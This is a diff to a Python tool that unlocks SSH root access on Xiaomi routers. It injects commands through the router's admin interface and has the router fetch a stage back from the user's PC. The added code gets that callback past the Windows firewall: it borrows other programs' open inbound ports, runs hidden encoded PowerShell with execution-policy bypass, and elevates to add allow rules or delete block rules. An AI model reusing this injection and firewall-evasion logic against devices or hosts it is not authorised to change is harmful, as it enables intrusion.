@@ -18,6 +18,7 @@ unlock.py — 小米路由器 (MiWiFi) SSH 解锁，非交互，可由人或 AI 
   python unlock.py --check                                   # 只探测：型号/固件/登录/22 端口
   python unlock.py --web-password '后台密码' --root-password '新root密码'
   python unlock.py --web-password ... --chain a               # 只试链 A（默认 auto：先 B 后 A）
+  python unlock.py ... --port 8096 --fw-rule off              # 回连端口自己指定；不弹 UAC 改防火墙
 
 退出码：0 成功；2 后台登录失败；3 两条链都不可用（接口不存在/已修补）；
         4 注入已发出但路由器没来拉 stage（本机防火墙/AP 隔离/lhost 错）；
@@ -74,6 +75,8 @@ def http_get(url, timeout=10):
             return r.status, r.read().decode('utf-8', 'replace')
     except urllib.error.HTTPError as e:
         return e.code, e.read().decode('utf-8', 'replace')
+    except OSError as e:                     # URLError / 连接或读取超时：没有拿到 HTTP 响应
+        return 0, 'no response: %s' % e
 
 
 def http_post(url, data, timeout=25):
@@ -86,6 +89,8 @@ def http_post(url, data, timeout=25):
             return r.status, r.read().decode('utf-8', 'replace')
     except urllib.error.HTTPError as e:
         return e.code, e.read().decode('utf-8', 'replace')
+    except OSError as e:                     # 注入后路由器要先把 payload 跑完才回包；回连被防火墙拦住时这里会超时
+        return 0, 'no response: %s' % e
 
 
 def local_ip_for(target):
@@ -514,6 +519,146 @@ def ssh_cmd(plain_ok, host, port):
     return 'ssh -p %d root@%s' % (port, host)
 
 
+# --------------------------------------------------------------------------- 本机防火墙 / 回连端口
+# 路由器要主动来电脑拉取 stage，所以电脑必须放行入站 TCP。Windows 上非管理员加不了防火墙规则，
+# 但电脑里通常已有一些“任意程序可用”的入站放行端口（各种软件安装时加的）——直接借用最省事；
+# 实在没有，再弹一次 UAC（管理员确认）加一条只放行该端口的规则。
+DEFAULT_PORT = 8000
+FW_RULE_NAME = 'miwifi-ssh-unlock'
+
+_FW_PS = r'''
+$ErrorActionPreference = 'Stop'
+$fw = New-Object -ComObject HNetCfg.FwPolicy2
+$prof = [int]$fw.CurrentProfileTypes
+$on = $false
+foreach ($p in 1,2,4,8) { if ((($prof -band $p) -ne 0) -and $fw.FirewallEnabled($p)) { $on = $true } }
+'ON ' + $on
+foreach ($x in $fw.Rules) {
+  if (-not $x.Enabled -or (($x.Profiles -band $prof) -eq 0)) { continue }
+  if ($x.Direction -eq 1 -and $x.Action -eq 0 -and $x.ApplicationName) { 'BLOCK ' + $x.ApplicationName; continue }
+  if ($x.Direction -ne 1 -or $x.Action -ne 1 -or $x.Protocol -ne 6) { continue }
+  if ($x.ApplicationName -or $x.LocalAppPackageId -or $x.LocalUserOwner) { continue }
+  if ($x.serviceName -and $x.serviceName -ne 'All') { continue }
+  if ($x.LocalUserAuthorizedList -or $x.RemoteUserAuthorizedList -or $x.RemoteMachineAuthorizedList) { continue }
+  $ra = $x.RemoteAddresses -split ','
+  if (-not ($ra -contains '*' -or $ra -contains 'LocalSubnet')) { continue }
+  if ($x.LocalAddresses -and $x.LocalAddresses -ne '*') { continue }
+  if ($x.InterfaceTypes -and $x.InterfaceTypes -ne 'All' -and $x.InterfaceTypes -notmatch 'Lan') { continue }
+  if ($x.LocalPorts -match '^\d+$') { 'PORT ' + $x.LocalPorts + ' ' + $x.Name }
+  elseif ($x.LocalPorts -match '^\d+-\d+$') { 'RANGE ' + $x.LocalPorts + ' ' + $x.Name }
+}
+'''
+
+
+def _run_powershell(script, timeout=60):
+    """跑一段 PowerShell（-EncodedCommand，免引号地狱）。返回 (returncode, stdout, stderr)；起不来返回 None。"""
+    ps = shutil.which('powershell.exe') or shutil.which('powershell')
+    if not ps:
+        return None
+    enc = base64.b64encode(script.encode('utf-16-le')).decode('ascii')
+    try:
+        p = subprocess.run([ps, '-NoProfile', '-NonInteractive', '-ExecutionPolicy', 'Bypass', '-EncodedCommand', enc],
+                           stdin=subprocess.DEVNULL, stdout=subprocess.PIPE, stderr=subprocess.PIPE, timeout=timeout,
+                           creationflags=getattr(subprocess, 'CREATE_NO_WINDOW', 0))
+    except (OSError, subprocess.TimeoutExpired):
+        return None
+    dec = lambda b: b.decode('mbcs', 'replace') if sys.platform.startswith('win') else b.decode('utf-8', 'replace')
+    return p.returncode, dec(p.stdout or b''), dec(p.stderr or b'')
+
+
+def windows_firewall_ports():
+    """读取 Windows 防火墙里“任意程序都能监听”的入站 TCP 放行端口。
+    返回 None = 无法判断（非 Windows / 读不到）；{'on': False} = 防火墙没开；
+    否则 {'on': True, 'ports': {端口: 规则名}, 'ranges': [(起, 止, 规则名)], 'blocks': 针对本 python 的入站阻止规则数}。"""
+    if not sys.platform.startswith('win'):
+        return None
+    res = _run_powershell(_FW_PS, timeout=60)
+    if res is None or res[0] != 0:
+        return None
+    info = {'on': False, 'ports': {}, 'ranges': [], 'blocks': 0}
+    me = os.path.basename(sys.executable).lower()
+    for line in res[1].splitlines():
+        line = line.strip()
+        try:
+            if line == 'ON True':
+                info['on'] = True
+            elif line.startswith('BLOCK '):
+                if os.path.basename(line[6:].strip().strip('"').strip()).lower() == me:
+                    info['blocks'] += 1
+            elif line.startswith('PORT '):
+                _, num, name = line.split(' ', 2)
+                info['ports'][int(num)] = name.strip()
+            elif line.startswith('RANGE '):
+                _, rng, name = line.split(' ', 2)
+                lo, hi = rng.split('-')
+                info['ranges'].append((int(lo), int(hi), name.strip()))
+        except ValueError:
+            continue
+    return info
+
+
+def port_free(port):
+    """本机这个 TCP 端口现在是否能监听"""
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    try:
+        s.bind(('0.0.0.0', port))
+        return True
+    except OSError:
+        return False
+    finally:
+        s.close()
+
+
+def fw_port_allowed(fw, port):
+    return bool(fw and fw.get('on') and (port in fw.get('ports', {})
+               or any(lo <= port <= hi for lo, hi, _ in fw.get('ranges', []))))
+
+
+def pick_local_port(explicit=None):
+    """选择路由器回连用的本机端口。返回 (端口, 说明列表, 状态, 防火墙信息)。
+    状态：'ok' 已放行 / 'blocked' 确定没放行 / 'unknown' 无法判断（非 Windows 或读不到规则）。
+    explicit：用户用 --port 指定的端口，不自动换。"""
+    want = explicit or DEFAULT_PORT
+    fw = windows_firewall_ports()
+    if fw is None:
+        return want, [], 'unknown', None
+    if not fw['on']:
+        return want, ['本机 Windows 防火墙未开启，回连端口 %d 可直接使用' % want], 'ok', fw
+    if fw_port_allowed(fw, want):
+        return want, [], 'ok', fw
+    if explicit:
+        return want, ['[!] 本机防火墙没有放行你指定的端口 %d' % want], 'blocked', fw
+    # 借用已有的“任意程序”放行端口：优先单个端口的，其次端口段里空闲的
+    cands = [(p, n) for p, n in sorted(fw['ports'].items()) if p > 1023 and port_free(p)]
+    for lo, hi, n in fw['ranges']:
+        start = max(lo, 1024)
+        cands += [(p, n) for p in range(start, min(hi, start + 500) + 1) if port_free(p)]
+    cands.sort()
+    if cands:
+        return cands[0][0], ['本机防火墙没放行 %d，自动改用已放行的端口 %d（借用已有入站规则“%s”）'
+                             % (want, cands[0][0], cands[0][1])], 'ok', fw
+    return want, ['本机防火墙没放行 %d，也没有可借用的入站放行端口' % want], 'blocked', fw
+
+
+def fw_allow_elevated(port, drop_blocks=False, timeout=240):
+    """弹一次 UAC，以管理员身份给本机放行入站 TCP port（可选：同时删掉以前误点“取消”给 python 加的阻止规则）。
+    返回 (是否执行成功, 说明)。是否真的放行以调用方重新读取防火墙为准。"""
+    inner = 'netsh advfirewall firewall add rule name="%s" dir=in action=allow protocol=TCP localport=%d' % (
+        FW_RULE_NAME, port)
+    if drop_blocks:
+        inner += ' & netsh advfirewall firewall delete rule dir=in action=block program="%s"' % sys.executable
+    script = ("$ErrorActionPreference='Stop'; "
+              "$p = Start-Process -FilePath 'cmd.exe' -ArgumentList '/c %s' -Verb RunAs -Wait -PassThru -WindowStyle Hidden; "
+              "'DONE ' + $p.ExitCode" % inner.replace("'", "''"))
+    res = _run_powershell(script, timeout=timeout)
+    if res is None:
+        return False, '无法启动 powershell 或等待管理员确认超时'
+    if res[0] != 0:
+        err = (res[2] or '').strip().splitlines()
+        return False, '没有获得管理员权限（UAC 被取消，或当前会话无法弹出确认框）' + (': ' + err[0][:120] if err else '')
+    return True, '已添加入站放行规则 %s（TCP %d）' % (FW_RULE_NAME, port)
+
+
 # --------------------------------------------------------------------------- main
 def main():
     ap = argparse.ArgumentParser(description='小米路由器 SSH 解锁（非交互）')
@@ -523,7 +668,10 @@ def main():
     ap.add_argument('--root-password', default=os.environ.get('MIWIFI_ROOT_PW'),
                     help='要设置的 SSH root 密码；也可用环境变量 MIWIFI_ROOT_PW；不填则自动生成并打印一次')
     ap.add_argument('--chain', choices=['auto', 'a', 'b'], default='auto', help='注入链，默认 auto（先 B 后 A）')
-    ap.add_argument('--port', type=int, default=8000, help='本机 HTTP 回连端口，默认 8000（需放行入站）')
+    ap.add_argument('--port', type=int, default=None,
+                    help='本机 HTTP 回连端口。默认自动：优先 %d；本机防火墙没放行时自动改用一个已放行的端口' % DEFAULT_PORT)
+    ap.add_argument('--fw-rule', choices=['auto', 'on', 'off'], default='auto',
+                    help='本机防火墙没有可用放行端口时，是否弹 UAC 以管理员身份加放行规则；默认 auto（需要时才弹）')
     ap.add_argument('--lhost', default=None, help='本机被路由器访问的 IP，默认自动探测')
     ap.add_argument('--ssh-port', type=int, default=22)
     ap.add_argument('--wait', type=int, default=25, help='等待路由器拉取 stage 的秒数，默认 25')
@@ -609,17 +757,32 @@ def main():
     if not lhost:
         print('[-] 无法确定本机 IP，请用 --lhost 指定路由器能访问到的本机地址')
         return 1
+    # ---- 选回连端口：避开本机防火墙（Windows 非管理员加不了规则，优先借用已放行的端口）
+    port, notes, fw_state, fw = pick_local_port(args.port)
+    for n in notes:
+        print(n if n.startswith('[') else '[i] ' + n)
+    if fw_state == 'blocked' and args.fw_rule != 'off':
+        blocks = (fw or {}).get('blocks', 0)
+        print('[i] 需要管理员权限给本机放行入站 TCP %d：即将弹出 UAC 确认框，请点“是”%s'
+              % (port, '（同时删除以前误点“取消”给 python 加的阻止规则）' if blocks else ''))
+        okfw, why = fw_allow_elevated(port, drop_blocks=blocks > 0)
+        print(('[i] ' + why) if okfw else ('[!] 自动放行未成功：%s' % why))
+        if okfw:
+            fw_state = 'ok' if fw_port_allowed(windows_firewall_ports(), port) else 'blocked'
+
     files = {}
     try:
-        srv = StageServer(args.port, files)
+        srv = StageServer(port, files)
     except OSError as e:
-        print('[-] 本机端口 %d 无法监听（%s），换一个 --port（并放行防火墙）' % (args.port, e))
+        print('[-] 本机端口 %d 无法监听（%s），换一个 --port（并放行防火墙）' % (port, e))
         return 1
     threading.Thread(target=srv.serve_forever, daemon=True).start()
-    print('[*] 临时 HTTP 服务 0.0.0.0:%d；路由器将回连 http://%s:%d/S' % (args.port, lhost, args.port))
-    if sys.platform.startswith('win'):
-        print('[i] Windows：若 30 秒内没有回连，多半是防火墙拦了入站。放行命令(管理员)：\n'
-              '    netsh advfirewall firewall add rule name="miwifi-unlock" dir=in action=allow protocol=TCP localport=%d' % args.port)
+    print('[*] 临时 HTTP 服务 0.0.0.0:%d；路由器将回连 http://%s:%d/S' % (port, lhost, port))
+    if fw_state != 'ok':
+        print('[i] 注意：这个端口未能确认已放行入站。若弹出“Windows 安全中心警报”请点“允许访问”；'
+              '若始终没有回连，用管理员执行：\n'
+              '    netsh advfirewall firewall add rule name="%s" dir=in action=allow protocol=TCP localport=%d'
+              % (FW_RULE_NAME, port))
 
     def wait_stage(timeout):
         end = time.time() + timeout
@@ -633,13 +796,13 @@ def main():
     fetched = False
     any_route = False
     rules = []
-    stage_b = build_stage(rootpw, lhost, args.port)
-    stage_a = build_stage(rootpw, lhost, args.port, 'rm -f /tmp/.miwifi_s')
+    stage_b = build_stage(rootpw, lhost, port)
+    stage_a = build_stage(rootpw, lhost, port, 'rm -f /tmp/.miwifi_s')
     for ch in order:
         print('\n=== 注入链 %s ===' % ch.upper())
         if ch == 'b':
             files['/S'] = stage_b
-            st = chain_b(r, lhost, args.port)
+            st = chain_b(r, lhost, port)
             if st == 404:
                 print('[-] 接口不存在（该固件没有这条路由）')
                 continue
@@ -647,10 +810,12 @@ def main():
             fetched = wait_stage(args.wait)
             if not fetched:
                 print('[!] 链 B 未完成（未收到 /DONE）；回连记录: %s' % [p for _, p in srv.hits])
+                if st == 0:
+                    print('[i] 接口请求超时：注入已发出，但路由器连不上电脑的回连端口（payload 里的 curl 还在等）')
         else:
             files['/S'] = stage_a
             for attempt in (chain_a, chain_a_post):
-                st, used = attempt(r, lhost, args.port)
+                st, used = attempt(r, lhost, port)
                 rules += used
                 if st == 404:
                     print('[-] 接口不存在（该固件没有 set_macfilter_rules）')
@@ -686,6 +851,9 @@ def main():
     if not srv.hits:
         print('[-] 路由器没有来拉取 stage。排查：① 本机防火墙入站(Windows 用上面的 netsh；macOS 允许 python 接受入站)'
               ' ② 路由器是否开了 AP 隔离/访客网络 ③ --lhost 是否为同网段 IP ④ 该固件两条链都已修补')
+        if sys.platform.startswith('win'):
+            print('[i] 如果刚才弹出过“Windows 安全中心警报”并且点了“允许访问”，现在直接重新运行一次即可；'
+                  '点了“取消”的话，重新运行时脚本会检测到并请求删除那条阻止规则')
         return 4
     if not fetched:
         print('[-] 路由器拉取了 stage 但没有跑完（没有 /DONE 回调）。看回连记录；可换 --chain 再试一次。')
